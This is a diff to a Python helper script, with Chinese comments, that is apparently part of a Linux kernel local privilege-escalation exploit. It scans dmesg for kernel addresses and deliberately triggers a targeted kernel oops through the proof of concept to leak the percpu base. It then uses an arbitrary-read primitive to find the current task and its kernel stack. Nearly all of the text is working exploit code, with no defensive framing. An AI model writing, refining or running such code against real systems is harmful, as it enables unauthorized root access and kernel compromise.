@@ -27,11 +27,20 @@ def dump(anchor, base, ln, out):
             if d: return d
     return b""
 
-def anchors(text):
-    a = [int(x, 16) & ~0xffff for x in re.findall(r"\bffff8a8[0-9a-f]{8,11}\b", text)]
-    seen, out = set(), []
-    for v in a:
-        if v not in seen: seen.add(v); out.append(v)
+def anchors(text, percpu=0):
+    """从 dmesg 里挑可当读通道锚点的地址：排除镜像静态段和 percpu 自身。"""
+    out, seen = [], set()
+    for x in re.findall(r"\bffff[0-9a-f]{10,12}\b", text):
+        v = int(x, 16)
+        if not (0xffff800000000000 <= v < 0xffffff0000000000):   # 只要内核区
+            continue
+        if v >= 0xffffffff00000000:                               # 排除镜像静态段
+            continue
+        if percpu and abs(v - percpu) < 0x400000:                 # 排除 percpu 自身
+            continue
+        v &= ~0xffff
+        if v not in seen:
+            seen.add(v); out.append(v)
     return out
 
 def q(anchor, addr):
@@ -41,8 +50,9 @@ def q(anchor, addr):
 def main():
     t = dmesg()
     gs = re.search(r"GS:(ffff[0-9a-f]+)", t)
-    if not gs:                                   # 没有就制造一次可控 oops
-        print("[*] dmesg 无 GS，制造一次靶向 oops ...")
+    anc0 = anchors(t)
+    if not gs or not anc0:                      # 缺 GS 或缺堆锚点 -> 打一次靶向 oops
+        print("[*] 缺 percpu/锚点，制造一次靶向 oops ...")
         subprocess.run([LPE], cwd=POC, env=dict(os.environ, MODE="lpe", STAGE="probe"),
                        capture_output=True, timeout=60)
         t = dmesg(); gs = re.search(r"GS:(ffff[0-9a-f]+)", t)
@@ -50,12 +60,23 @@ def main():
     percpu = int(gs.group(1), 16)
     print("[*] percpu 基址 = %016x" % percpu)
 
-    anc = anchors(t)
+    anc = anchors(t, percpu)
+    if not anc:
+        print("[*] 仍无锚点，再打一次 oops ...")
+        subprocess.run([LPE], cwd=POC, env=dict(os.environ, MODE="lpe", STAGE="probe"),
+                       capture_output=True, timeout=60)
+        anc = anchors(dmesg(), percpu)
     if not anc: print("[!] 没有可用的直接映射锚点"); return 1
-    anchor = anc[0]; print("[*] 锚点 = %016x" % anchor)
+    anchor = anc[0]; print("[*] 锚点 = %016x (%d 个候选)" % (anchor, len(anc)))
 
-    cur = q(anchor, percpu + PCPU_HOT_OFF)
-    if not cur or not (0xffff800000000000 <= cur < 0xffffff0000000000):
+    cur = 0
+    for a in anc[:8]:
+        v = q(a, percpu + PCPU_HOT_OFF)
+        if 0xffff800000000000 <= v < 0xffffff0000000000:
+            anchor, cur = a, v
+            print("[*] 可用锚点 = %016x" % a)
+            break
+    if not cur:
         print("[!] 读 current_task 失败"); return 1
     print("[*] current_task = %016x" % cur)
     stkp = q(anchor, cur + task_stack_off)
